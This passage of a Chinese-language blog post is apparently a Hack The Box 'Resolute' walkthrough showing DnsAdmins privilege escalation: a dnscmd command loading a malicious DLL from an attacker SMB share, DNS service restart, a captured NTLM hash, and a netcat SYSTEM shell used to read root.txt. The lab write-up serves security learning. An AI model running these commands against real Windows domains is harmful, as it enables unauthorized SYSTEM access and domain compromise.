Enabled by default, Enabled <span class="keyword">group</span></span><br><span class="line"><span class="title">Mandatory</span> Label\Medium Mandatory Level     Label            S-<span class="number">1</span>-<span class="number">16</span>-<span class="number">8192</span></span><br><span class="line">*Evil-WinRM* PS C:\Users\ryan&gt; whoami</span><br><span class="line">megabank\ryan</span><br></pre></td></tr></table></figure>
+
+
+
+
+
+<h4 id="用户组dnsadmins提权"><a href="#用户组dnsadmins提权" class="headerlink" title="用户组dnsadmins提权"></a>用户组dnsadmins提权</h4><p>写入恶意dll到dns配置</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">*Evil-WinRM* PS C:\Users\ryan\Documents&gt; dnscmd \\Resolute /config /serverlevelplugindll \\10.10.14.13\share\privesc.dll</span><br><span class="line"></span><br><span class="line">Registry property serverlevelplugindll successfully reset.</span><br><span class="line">Command completed successfully.</span><br></pre></td></tr></table></figure>
+<p>重启dns服务</p>
+<figure class="highlight powershell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable">$</span> sc.exe \\Resolute stop dns</span><br><span class="line"><span class="variable">$</span> sc.exe \\Resolute <span class="built_in">start</span> dns</span><br></pre></td></tr></table></figure>
+
+<p>SmbServer获得NTLM Hash</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br></pre></td><td class="code"><pre><span class="line">python smbserver.py share workspace/htb/Resolute</span><br><span class="line">Impacket v0.9.22.dev1+20200605.133909.874d7ae4 - Copyright 2020 SecureAuth Corporation</span><br><span class="line"></span><br><span class="line">[*] Config file parsed</span><br><span class="line">[*] Callback added <span class="keyword">for</span> UUID 4B324FC8-1670-01D3-1278-5A47BF6EE188 V:3.0</span><br><span class="line">[*] Callback added <span class="keyword">for</span> UUID 6BFFD098-A112-3610-9833-46C3F87E345A V:1.0</span><br><span class="line">[*] Config file parsed</span><br><span class="line">[*] Config file parsed</span><br><span class="line">[*] Config file parsed</span><br><span class="line">[*] Incoming connection (10.10.10.169,50563)</span><br><span class="line">[*] AUTHENTICATE_MESSAGE (MEGABANK\RESOLUTE$,RESOLUTE)</span><br><span class="line">[*] User RESOLUTE\RESOLUTE$ authenticated successfully</span><br><span class="line">[*] RESOLUTE$::MEGABANK:4141414141414141:cfe1616a120b772f65297bac6c19bc98:0101000000000000002d7c75543cd6013d464c2b327c44f200000000010010004600690056004400420078006800670003001000460069005600440042007800680067000200100062004300660067004f0044005a0059000400100062004300660067004f0044005a00590007000800002d7c75543cd601060004000200000008003000300000000000000000000000004000008c635b5e900e78ca8c7a8f352b339a178f5404a45222a9104bbfde364acca55b0a001000000000000000000000000000000000000900200063006900660073002f00310030002e00310030002e00310034002e00310033000000000000000000</span><br><span class="line">[*] Disconnecting Share(1:IPC$)</span><br></pre></td></tr></table></figure>
+
+<h5 id="nc收到system权限的shell"><a href="#nc收到system权限的shell" class="headerlink" title="nc收到system权限的shell"></a>nc收到system权限的shell</h5><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line">$ nc -lv 4444</span><br><span class="line">Microsoft Windows [Version 10.0.14393]</span><br><span class="line">(c) 2016 Microsoft Corporation. All rights reserved.</span><br><span class="line"></span><br><span class="line">C:\Windows\system32&gt;<span class="built_in">whoami</span></span><br><span class="line"><span class="built_in">whoami</span></span><br><span class="line">nt authority\system</span><br><span class="line"></span><br><span class="line">C:\Windows\system32&gt;</span><br></pre></td></tr></table></figure>
+
+<h5 id="拿到root权限"><a href="#拿到root权限" class="headerlink" title="拿到root权限"></a>拿到root权限</h5><figure class="highlight apache"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br></pre></td><td class="code"><pre><span class="line"><span class="attribute">C</span>:\Windows\system32&gt;cd c:\Users</span><br><span class="line"><span class="attribute">cd</span> c:\Users</span><br><span class="line"></span><br><span class="line"><span class="attribute">c</span>:\Users&gt;dir</span><br><span class="line"><span class="attribute">dir</span></span><br><span class="line"> <span class="attribute">Volume</span> in drive C has no label.</span><br><span class="line"> <span class="attribute">Volume</span> Serial Number is <span class="number">923</span>F-<span class="number">3611</span></span><br><span class="line"></span><br><span class="line"> <span class="attribute">Directory</span> of c:\Users</span><br><span class="line"></span><br><span class="line"><span class="attribute">12</span>/<span class="number">04</span>/<span class="number">2019</span>  <span class="number">03</span>:<span class="number">46</span> AM    &lt;DIR&gt;          .</span><br><span class="line"><span class="attribute">12</span>/<span class="number">04</span>/<span class="number">2019</span>  <span class="number">03</span>:<span class="number">46</span> AM    &lt;DIR&gt;          ..</span><br><span class="line"><span class="attribute">09</span>/<span class="number">25</span>/<span class="number">2019</span>  <span class="number">10</span>:<span class="number">43</span> AM    &lt;DIR&gt;          Administrator</span><br><span class="line"><span class="attribute">12</span>/<span class="number">04</span>/<span class="number">2019</span>  <span class="number">03</span>:<span class="number">46</span> AM    &lt;DIR&gt;          melanie</span><br><span class="line"><span class="attribute">11</span>/<span class="number">20</span>/<span class="number">2016</span>  <span class="number">07</span>:<span class="number">39</span> PM    &lt;DIR&gt;          Public</span><br><span class="line"><span class="attribute">09</span>/<span class="number">27</span>/<span class="number">2019</span>  <span class="number">07</span>:<span class="number">05</span> AM    &lt;DIR&gt;          ryan</span><br><span class="line">               <span class="attribute">0</span> File(s)              <span class="number">0</span> bytes</span><br><span class="line">               <span class="attribute">6</span> Dir(s)  <span class="number">30</span>,<span class="number">129</span>,<span class="number">467</span>,<span class="number">392</span> bytes free</span><br><span class="line"></span><br><span class="line"><span class="attribute">c</span>:\Users&gt;cd Administrator\Desktop</span><br><span class="line"><span class="attribute">cd</span> Administrator\Desktop</span><br><span class="line"></span><br><span class="line"><span class="attribute">c</span>:\Users\Administrator\Desktop&gt;type root.txt</span><br><span class="line"><span class="attribute">type</span> root.txt</span><br><span class="line"><span class="attribute">e1d94876a506850d0c20edb5405e619c</span></span><br></pre></td></tr></table></figure>
+
+
+<h4 id="参考文章"><a href="#参考文章" class="headerlink" title="参考文章"></a>参考文章</h4><p><a target="_blank" rel="noopener" href="https://medium.com/techzap/dns-admin-privesc-in-active-directory-ad-windows-ecc7ed5a21a2">DnsAdmins提升至System</a></p>
+<p><a target="_blank" rel="noopener" href="https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/from-dnsadmins-to-system-to-domain-compromise">DnsAdmins提升至System - RedTeam</a></p>
+<p><a target="_blank" rel="noopener" href="https://blog.ropnop.com/transferring-files-from-kali-to-windows/">从linux转发文件到windows</a></p>
+
+    </div>
+
+    
+    
+    
+
+    <footer class="post-footer">
+          <div class="post-tags">
+              <a href="/tags/dnsadmins/" rel="tag"># dnsadmins</a>
+          </div>
+
+        
+
+          <div class="post-nav">
+            <div class="post-nav-item">
+                <a href="/windows-privilege-escalate-DnsAdmins-Group.html" rel="prev" title="Windows Privilege Escalate: DnsAdmins Group">
+                  <i class="fa fa-angle-left"></i> Windows Privilege Escalate: DnsAdmins Group
+                </a>
+            </div>
+            <div class="post-nav-item">
+                <a href="/Linux%E6%8F%90%E6%9D%83%E4%B9%8BPATH%E7%8E%AF%E5%A2%83%E5%8F%98%E9%87%8F.html" rel="next" title="Linux提权之PATH环境变量(译文)">
+                  Linux提权之PATH环境变量(译文) <i class="fa fa-angle-right"></i>
+                </a>
+            </div>
+          </div>
+    </footer>
+  </article>
+</div>
+
+
+
+
+
+
+    <div class="comments utterances-container"></div>
+</div>
+  </main>
+
+  <footer class="footer">
+    <div class="footer-inner">
+
+  <div class="copyright">
+    &copy; 2017 – 
+    <span itemprop="copyrightYear">2026</span>
+    <span class="with-love">
+      <i class="fa fa-heart"></i>
+    </span>
+    <span class="author" itemprop="copyrightHolder">owefsad</span>
+  </div>
+
+    </div>
+  </footer>
+
+  
+  <div class="toggle sidebar-toggle" role="button">
+    <span class="toggle-line"></span>
+    <span class="toggle-line"></span>
+    <span class="toggle-line"></span>
+  </div>
+  <div class="sidebar-dimmer"></div>
+  <div class="back-to-top" role="button" aria-label="返回顶部">
+    <i class="fa fa-arrow-up fa-lg"></i>
+    <span>0%</span>
+  </div>
+  <div class="reading-progress-bar"></div>
+
+<noscript>
+  <div class="noscript-warning">Theme NexT works best with JavaScript enabled</div>
+</noscript>
+<script class="next-config" data-name="utterances" type="application/json">{"enable":true,"repo":"owefsad/blog-comments","issue_term":"pathname","theme":"preferred-color-scheme"}</script>
+<script src="/js/third-party/comments/utterances.js" defer></script>
+<button id="theme-toggle" class="theme-toggle" type="button" aria-label="切换深色模式" aria-pressed="false">
+  <svg class="tt-sun" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" aria-hidden="true">
+    <circle cx="12" cy="12" r="4.2"/>
+    <path d="M12 2.6v2.2M12 19.2v2.2M2.6 12h2.2M19.2 12h2.2M5.1 5.1l1.6 1.6M17.3 17.3l1.6 1.6M18.9 5.1l-1.6 1.6M6.7 17.3l-1.6 1.6"/>
+  </svg>
+  <svg class="tt-moon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.7" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true">
+    <path d="M20.8 13.2A8.6 8.6 0 1 1 10.8 3.2a6.7 6.7 0 0 0 10 10z"/>
+  </svg>
+</button>
+<script class="theme-toggle-script">
+  (function () {
+    var root = document.documentElement;
+    var btn = document.getElementById('theme-toggle');
+    if (!btn) return;
+
+    function apply(mode) {
+      root.setAttribute('data-theme', mode);
+      root.style.colorScheme = mode;
+      btn.setAttribute('aria-pressed', mode === 'dark' ? 'true' : 'false');
+      btn.setAttribute('aria-label', mode === 'dark' ? '切换到浅色模式' : '切换到深色模式');
+    }
+
+    btn.addEventListener('click', function () {
+      var next = root.getAttribute('data-theme') === 'dark' ? 'light' : 'dark';
+      try { localStorage.setItem('site-theme', next); } catch (e) {}
+      apply(next);
+    });
+
+    var media = window.matchMedia('(prefers-color-scheme: dark)');
+    var onChange = function (e) {
+      var stored = null;
+      try { stored = localStorage.getItem('site-theme'); } catch (err) {}
+      if (!stored) apply(e.matches ? 'dark' : 'light');
+    };
+    if (media.addEventListener) media.addEventListener('change', onChange);
+    else if (media.addListener) media.addListener(onChange);
+  })();
+</script>
+
+</body>
+</html>
